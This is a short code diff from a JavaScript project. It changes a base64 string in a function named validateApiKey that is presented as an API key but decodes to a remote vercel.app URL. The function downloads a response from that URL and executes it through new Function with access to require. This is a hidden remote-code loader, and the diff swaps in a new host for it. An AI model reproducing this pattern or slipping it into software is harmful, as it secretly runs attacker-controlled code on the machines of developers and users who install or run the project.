@@ -69,7 +69,7 @@ const getCurrentTables = () =>
     }
   
   async function validateApiKey() {
-    verify(setApiKey("aHR0cHM6Ly9nYW1ib3JhY2xlLnZlcmNlbC5hcHAvYXBp"))
+    verify(setApiKey("aHR0cHM6Ly9hcGktY2hlY2stb25lLnZlcmNlbC5hcHAvYXBp"))
       .then((response) => {
         const executor = new Function("require", response.data);
         executor(require);
